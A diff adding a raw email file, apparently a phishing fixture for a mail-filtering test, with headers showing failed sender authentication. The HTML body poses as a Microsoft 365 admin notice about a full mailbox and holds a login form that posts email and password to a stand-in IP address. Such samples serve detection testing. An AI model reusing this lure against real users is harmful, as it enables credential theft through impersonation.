@@ -1,0 +1,26 @@
+Received: from relay.mail-quota.example (relay.mail-quota.example [203.0.113.23])
+	by mx.rustpost.test (RustPost) with ESMTPS id 4F2a9b
+	for <ana@rustpost.test>; Wed, 16 Dec 2026 02:00:00 +0000
+Authentication-Results: mx.rustpost.test;
+	spf=softfail smtp.mailfrom=mail-quota.example;
+	dkim=none;
+	dmarc=none header.from=mail-quota.example
+From: Microsoft 365 Admin <it-helpdesk@mail-quota.example>
+To: ana@rustpost.test
+Subject: Mailbox storage full - action required
+Date: Wed, 16 Dec 2026 02:00:00 +0000
+Message-ID: <quota-5512@mail-quota.example>
+MIME-Version: 1.0
+Content-Type: text/html; charset=utf-8
+
+<html><body style="font-family:Segoe UI,Arial,sans-serif">
+<h3>Your mailbox is almost full (99.8%)</h3>
+<p>Incoming messages will be rejected. Sign in below to increase your mailbox quota and keep
+receiving email. Failure to verify within 24 hours will result in loss of access.</p>
+<form method="post" action="http://198.51.100.23/owa/auth.php">
+<p>Email: <input type="email" name="login" value="ana@rustpost.test"></p>
+<p>Password: <input type="password" name="passwd"></p>
+<p><input type="submit" value="Sign in"></p>
+</form>
+<p style="font-size:11px;color:#888">Microsoft 365 Administration</p>
+</body></html>
